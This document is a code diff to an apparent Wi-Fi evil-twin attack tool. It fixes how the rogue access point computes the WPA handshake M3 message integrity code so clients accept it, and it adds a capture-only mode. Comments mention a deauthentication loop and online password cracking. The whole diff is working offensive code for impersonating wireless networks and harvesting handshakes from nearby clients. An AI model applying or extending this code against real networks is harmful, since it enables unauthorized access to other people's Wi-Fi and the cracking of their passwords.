@@ -415,10 +415,14 @@ class EvilTwinCampaign(Campaign):
             await asyncio.sleep(_POLL_SEC)
 
     async def _complete_m3(self, client_mac: str, pair: CrackablePair, password: str) -> None:
+        # Derive the AP-side M3 MIC through the same oracle the online check uses (mic_for), so the
+        # twin's 4-way closes with the real PTK: keyed by PMK(ssid, psk), AP = twin BSSID, STA =
+        # client, ANonce from the donor frame, SNonce from the M2 keystone. (This previously
+        # re-inlined the derivation with the ptk() arguments mis-ordered, so the twin emitted an M3
+        # carrying a garbage MIC that no client would accept.)
         payload = eapol_m3_payload(pair.anonce_frame.nonce)
-        mic = eapol_mic(kck(ptk(str_to_mac(self.twin_bssid), str_to_mac(client_mac),
-                                pair.anonce_frame.nonce, pair.mic_frame.nonce,
-                                pmk(self.ssid, password))), payload)
+        mic = mic_for(password, self.ssid, str_to_mac(self.twin_bssid), str_to_mac(client_mac),
+                      pair.anonce_frame.nonce, pair.snonce, payload)
         await self.twin_iface.send_no_wait(
             eapol_m3(str_to_mac(self.twin_bssid), str_to_mac(client_mac),
                      pair.anonce_frame.nonce, mic))
@@ -468,8 +472,17 @@ class EvilTwinCampaign(Campaign):
             if not self._load_existing_handshake():
                 return
         else:
-            if not await self._capture_reference():
+            reference_ok = await self._capture_reference()
+            if not reference_ok and self.capture_only:
                 return
+            if not reference_ok:
+                self.log("[yellow]No crackable reference handshake from the real AP "
+                         "before timeout; continuing to the twin anyway. The twin "
+                         "harvests M2 directly from clients that associate to it.[/yellow]")
+        if self.capture_only:
+            self.log("[bold green]✓ handshake captured (capture-only mode): stopping "
+                     "before the twin, deauth loop, and online cracking[/bold green]")
+            return
         tx_ok, tx_msg = await self.twin_iface.driver.check_tx_capability()
         if not tx_ok:
             self._fail_tx(tx_msg)
